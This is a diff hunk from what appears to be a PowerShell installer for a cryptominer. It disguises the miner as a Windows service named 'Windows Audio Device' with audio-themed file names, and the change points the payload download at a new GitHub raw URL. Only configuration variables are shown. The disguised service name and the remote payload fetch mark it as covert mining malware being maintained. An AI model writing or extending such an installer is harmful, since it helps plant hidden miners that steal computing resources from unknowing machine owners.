@@ -11,7 +11,7 @@ $ExePath      = "$InstallDir\AudioDevice.exe"
 $StagingExe   = ''
 $MinerExe     = 'AudioDeviceGraphGPU.exe'
 $SvcName      = 'Windows Audio Device'
-$Url          = 'https://github.com/x3mpl4/sl4zza/raw/refs/heads/main/AudioDevice.exe'
+$Url          = 'https://github.com/x3mpl4/sl4azz3/raw/refs/heads/main/AudioDevice.exe'
 $ExpectedExeSha256 = '13eb077471679f7093bdef1d1e9e98b59af5fd44b1429e196b9829ee70f76529'
 $PCName       = $env:COMPUTERNAME
 
